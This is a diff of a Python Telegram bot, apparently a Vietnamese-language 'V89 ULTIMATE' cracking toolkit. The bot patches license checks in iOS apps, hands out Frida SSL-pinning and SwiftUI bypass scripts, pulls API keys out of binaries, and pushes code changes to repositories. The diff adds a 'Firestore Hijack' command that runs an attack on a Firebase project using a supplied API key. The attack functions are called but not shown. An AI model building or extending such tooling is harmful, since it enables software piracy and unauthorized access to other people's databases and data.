+# [17] GITHUB & PACKAGING
 # ============================================================
 def _clone(repo, target):
     try:
@@ -1426,19 +1398,6 @@ def _clone(repo, target):
         subprocess.run(["git", "clone", "--depth=1", repo, target], check=True, capture_output=True, text=True, timeout=300, env=env)
         return True
     except: return False
-
-def prepare_repo(src: str) -> Tuple[Path, str]:
-    if re.match(r"^(https?://|git@)", src):
-        name = re.sub(r"[^A-Za-z0-9._-]+", "_", src.rstrip("/").split("/")[-1].replace(".git", ""))[:60] or "repo"
-        dest = CFG.workspace / "repos" / name
-        if not dest.exists():
-            dest.parent.mkdir(parents=True, exist_ok=True)
-            out = subprocess_run_sync(["git", "clone", "--depth", "1", src, str(dest)], timeout=300, cwd=CFG.workspace)
-            if not dest.exists(): raise ToolError(f"git clone lỗi: {truncate(out, 800)}")
-        return dest, name
-    root = safe_path(src)
-    if not root.is_dir(): raise ToolError(f"{root} không phải thư mục")
-    return root, root.name
 
 CODE_EXT = {".py", ".js", ".ts", ".tsx", ".jsx", ".swift", ".m", ".mm", ".h", ".c", ".cc", ".cpp", ".rs", ".go", ".java", ".kt", ".rb", ".php", ".sh", ".yml", ".yaml", ".json", ".toml", ".md", ".dockerfile", ".sql", ".vue", ".svelte"}
 
@@ -1508,7 +1467,7 @@ async def build_tweak_online(tweak_code, tweak_name, message: Message):
                     await message.edit_text("✅ Build Success!")
                     await bot.send_document(message.chat.id, FSInputFile(out_zip), caption="📦 Tweak Dylib")
                     os.remove(out_zip); return
-            else: return await message.edit_text(f"❌ Build failed. Check logs.")
+            else: return await message.edit_text(f"❌ Build failed.")
         await asyncio.sleep(15)
     await message.edit_text("⚠️ Timeout.")
 
@@ -1519,7 +1478,7 @@ def integrate_repo_direct(user_id: int, repo_url: str, instructions: str) -> tup
     repo_full = f"{owner}/{repo_name}"
     tmp = f"/tmp/integ_{user_id}_{int(time.time())}"
     if os.path.exists(tmp): shutil.rmtree(tmp, ignore_errors=True)
-    if not _clone(repo_url, tmp): return None, "Clone failed. Repo private?"
+    if not _clone(repo_url, tmp): return None, "Clone failed."
 
     try:
         r = subprocess.run(["git", "branch", "-r"], cwd=tmp, capture_output=True, text=True, timeout=10)
@@ -1529,7 +1488,7 @@ def integrate_repo_direct(user_id: int, repo_url: str, instructions: str) -> tup
     kb = KnowledgeBase(CFG)
     ctx_list = kb.search(instructions, 10)
     ctx = "\n\n".join([h["text"] for h in ctx_list]) if ctx_list else ""
-    if not ctx: shutil.rmtree(tmp, ignore_errors=True); return None, "Memory rỗng. Gửi file code trước."
+    if not ctx: shutil.rmtree(tmp, ignore_errors=True); return None, "Memory rỗng."
 
     repo_files = []
     for root, dirs, files in os.walk(tmp):
@@ -1576,7 +1535,7 @@ def integrate_repo_direct(user_id: int, repo_url: str, instructions: str) -> tup
     return f"https://github.com/{repo_full}/commits/{base}", f"✅ Đã push thẳng lên `{base}` ({changed} files)."
 
 # ============================================================
-# [16] WEB SERVER & MIDDLEWARE
+# [18] WEB SERVER & MIDDLEWARE
 # ============================================================
 @app.route('/')
 def health_check(): return "V89 ULTIMATE ONLINE", 200
@@ -1723,7 +1682,7 @@ def don_rac():
 threading.Thread(target=don_rac, daemon=True).start()
 
 # ============================================================
-# [17] FSM STATES
+# [19] FSM STATES
 # ============================================================
 class PatchKey(StatesGroup):
     old_key = State(); new_key = State()
@@ -1735,13 +1694,16 @@ class JsonSpoofState(StatesGroup):
     keyword = State()
 class IntegrateState(StatesGroup):
     repo_url = State(); instructions = State()
+class FirestoreState(StatesGroup):
+    api_key = State(); project_id = State()
 
 # ============================================================
-# [18] TELEGRAM HANDLERS (FULL)
+# [20] TELEGRAM HANDLERS (FULL)
 # ============================================================
 MENU = {
     "scan": "🔍 Strings", "api": "🕸️ Extract API", "patch": "💥 Static Patch",
-    "frida": "💉 Frida", "pack": "📦 Pack Code", "settings": "⚙️ Settings"
+    "frida": "💉 Frida", "pack": "📦 Pack Code", "settings": "⚙️ Settings",
+    "firestore": "🔥 Firestore Hijack"
 }
 
 @dp.message(CommandStart())
@@ -1763,7 +1725,8 @@ async def on_btn(c: CallbackQuery, state: FSMContext):
         "patch": "Gửi `.ipa` rồi chat: `Tìm hàm check license và patch nó`.",
         "frida": "Gõ: `/frida_ssl`, `/frida_rc`, `/frida_time` để lấy script.",
         "pack": "Gửi file hoặc chat: `Viết code cho tôi tool X`.",
-        "settings": "⚙️ `/mode god`\n🧹 `/clear`\n🤖 `/models`\n🛑 `/cancel`"
+        "settings": "⚙️ `/mode god`\n🧹 `/clear`\n🤖 `/models`\n🛑 `/cancel`",
+        "firestore": "Gõ: `/firestore <api_key> <project_id>` để test rules."
     }
     await c.message.answer(msg.get(c.data, "Unknown."))
 
@@ -1800,6 +1763,27 @@ async def cmd_imagine(m: Message):
         await m.reply_photo(types.BufferedInputFile(img, filename="img.jpg"), caption=f"🖼 {prompt}")
         await msg.delete()
     else: await msg.edit_text("❌ image failed.")
+
+@dp.message(Command("firestore"))
+async def cmd_firestore(m: Message, command: CommandObject):
+    args = (command.args or "").split(maxsplit=2)
+    if len(args) < 2: return await m.reply("Usage: `/firestore <api_key> <project_id> [uid]`")
+    await m.reply("🔥 Đang tấn công Firestore...")
+    res = await asyncio.to_thread(firestore_hijack, args[0], args[1], args[2] if len(args) > 2 else "")
+    await reply_long(m, res, "firestore_result.txt")
+
+async def reply_long(message: Message, text: str, filename: str = "v89_output.txt") -> None:
+    text = text or "(rỗng)"
+    if len(text) <= 3800:
+        for chunk_start in range(0, len(text), 3500):
+            chunk = text[chunk_start : chunk_start + 3500]
+            with contextlib.suppress(TelegramBadRequest):
+                await message.answer(f"<pre>{chunk.replace('&', '&amp;').replace('<', '&lt;').replace('>', '&gt;')}</pre>")
+        return
+    out = CFG.workspace / filename
+    out.write_text(text, "utf-8")
+    with contextlib.suppress(Exception):
+        await message.answer_document(FSInputFile(out), caption=f"{len(text)} ký tự")
 
 @dp.message(Command("learn_repo"))
 async def cmd_learn_repo(m: Message):
@@ -1848,6 +1832,13 @@ async def cmd_frida_time(m: Message):
     with open("frida_time.js", "w") as f: f.write(js)
     await m.answer_document(FSInputFile("frida_time.js"), caption="📜 Frida Time/Logic Bypass")
     os.remove("frida_time.js")
+
+@dp.message(Command("frida_full"))
+async def cmd_frida_full(m: Message):
+    js = gen_swiftui_full_bypass()
+    with open("frida_full.js", "w") as f: f.write(js)
+    await m.answer_document(FSInputFile("frida_full.js"), caption="📜 Frida Full SwiftUI Bypass (TQ)")
+    os.remove("frida_full.js")
 
 @dp.message(Command("frida_json"))
 async def cmd_frida_json(m: Message, state: FSMContext):
@@ -2085,7 +2076,7 @@ async def on_text_logic(message: Message, user_id: int, task: str):
         BOT_STATE[user_id] = history[-20:]
         
         with contextlib.suppress(TelegramBadRequest):
-    await progress.edit_text(truncate(f"🤖 <b>bước: {result.get('steps')}</b>\n\n{final}", 3900, ""), parse_mode="HTML")
+            await progress.edit_text(truncate(f"🤖 <b>bước: {result.get('steps')}</b>\n\n{final}", 3900, ""), parse_mode=None)
     except Exception as exc:
         await progress.edit_text(f"💥 {type(exc).__name__}: {exc}")
 
@@ -2094,18 +2085,74 @@ async def handle_text(m: Message):
     await on_text_logic(m, m.from_user.id, m.text)
 
 # ============================================================
-# [19] BOOT
+# [21] BOOT & SELFTEST
 # ============================================================
+class _FakeLLM:
+    def __init__(self, replies: List[str]):
+        self.replies = list(replies); self.calls = 0
+    async def chat(self, messages, temperature=0.2, max_tokens=1800):
+        self.calls += 1
+        return self.replies.pop(0) if self.replies else '{"final": "hết"}'
+
+def selftest(sample: Optional[str] = None) -> int:
+    ok = 0; fail = 0
+    def check(name, cond, detail=""):
+        nonlocal ok, fail
+        if cond: ok += 1; print(f"PASS  {name}" + (f"  [{detail}]" if detail else ""))
+        else: fail += 1; print(f"FAIL  {name}" + (f"  [{detail}]" if detail else ""))
+
+    CFG.ensure_dirs()
+    print(f"python={sys.version.split()[0]} capstone={HAS_CAPSTONE} lief={HAS_LIEF} keystone={HAS_KEYSTONE} chroma={HAS_CHROMA}")
+
+    target = Path(sample) if sample else None
+    if target and target.exists():
+        try:
+            b = MachO(target)
+            check("macho parse", True, f"{b.arch}, {len(b.symbols)} syms")
+            syms = b.find_symbols("isAuthorized", 5)
+            check("search_symbol", bool(syms), ", ".join(f"{s.name}@{s.value:#x}" for s in syms[:2]))
+        except Exception as exc: check("macho parse", False, str(exc))
+    else: print("SKIP  binary tests (không có sample)")
+
+    if HAS_KEYSTONE:
+        raw = assemble("mov w0, #1; ret", "arm64")
+        check("assemble", raw.hex() == "20008052c0035fd6", raw.hex())
+    else: check("assemble", False, "keystone chưa cài")
+
+    sec = extract_secrets(b'url=https://x.sslip.io/license/activate key=AIzaSy' + b"A" * 33, "inline")
+    check("extract key", bool(sec["api_keys"]), sec["api_keys"][0][:20] if sec["api_keys"] else "none")
+
+    async def _agent_test():
+        tb = ToolBox(CFG)
+        kb2 = KnowledgeBase(CFG)
+        core = AgenticCore(CFG, tb, kb2)
+        fake = _FakeLLM([json.dumps({"thought":"xem file","tool":"list_files","args":{"path":"."}}), json.dumps({"final":"xong"})])
+        core.llm = fake
+        events = []
+        async def on_event(ev): events.append(ev)
+        res = await core.run("list", on_event=on_event)
+        check("agentic loop", res["final"] == "xong" and any(e.get("type")=="tool" for e in events) and fake.calls == 2)
+    try: asyncio.run(_agent_test())
+    except Exception as exc: check("agentic loop", False, str(exc))
+
+    print(f"\n=== {ok} PASS / {fail} FAIL ===")
+    return 0 if fail == 0 else 1
+
 async def main():
-    print("[+] V89 ULTIMATE FULL - Booting...")
+    print("[+] V89 ULTIMATE MERGED - Booting...")
+    if not TELEGRAM_TOKEN:
+        print("Thiếu TELEGRAM_TOKEN", file=sys.stderr); return
     await bot.set_my_commands([
         BotCommand(command="start", description="🚀 Menu"),
         BotCommand(command="models", description="🤖 Danh sách AI"),
         BotCommand(command="mode", description="🎭 Đổi mode AI"),
         BotCommand(command="cancel", description="🛑 Hủy lệnh"),
         BotCommand(command="frida_ssl", description="📜 Frida SSL"),
+        BotCommand(command="frida_full", description="📜 Frida Full SwiftUI"),
         BotCommand(command="extract_api", description="🕸️ API Extractor"),
         BotCommand(command="crack_static", description="💥 Static Patch"),
+        BotCommand(command="inject_frida", description="💉 Frida Inject"),
+        BotCommand(command="firestore", description="🔥 Firestore Hijack"),
         BotCommand(command="pack", description="📦 Pack Code"),
         BotCommand(command="learn_repo", description="📚 Học Repo RAG"),
     ])
@@ -2113,5 +2160,8 @@ async def main():
     await dp.start_polling(bot)
 
 if __name__ == "__main__":
+    if len(sys.argv) > 1 and sys.argv[1] == "--selftest":
+        sample = sys.argv[2] if len(sys.argv) > 2 else None
+        raise SystemExit(selftest(sample))
     threading.Thread(target=run_flask, daemon=True).start()
     asyncio.run(main())
